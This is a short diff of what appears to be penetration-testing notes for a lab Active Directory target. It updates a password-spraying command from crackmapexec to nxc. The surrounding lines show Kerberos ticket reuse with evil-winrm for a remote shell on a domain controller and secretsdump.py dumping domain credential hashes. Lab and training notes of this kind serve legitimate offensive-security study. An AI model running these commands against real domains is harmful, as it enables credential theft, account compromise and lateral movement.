@@ -68,7 +68,7 @@ KRB5CCNAME=loot/user.ccache evil-winrm -i dc01.corp.local -r CORP.LOCAL
 secretsdump.py CORP.LOCAL/user:'<password>'@10.10.10.161 -just-dc
 
 # Spray cracked password
-crackmapexec smb 10.10.10.161 -u loot/users.txt -p '<cracked>' --continue-on-success
+nxc smb 10.10.10.161 -u loot/users.txt -p '<cracked>' --continue-on-success
 ```
 
 ## Summary File
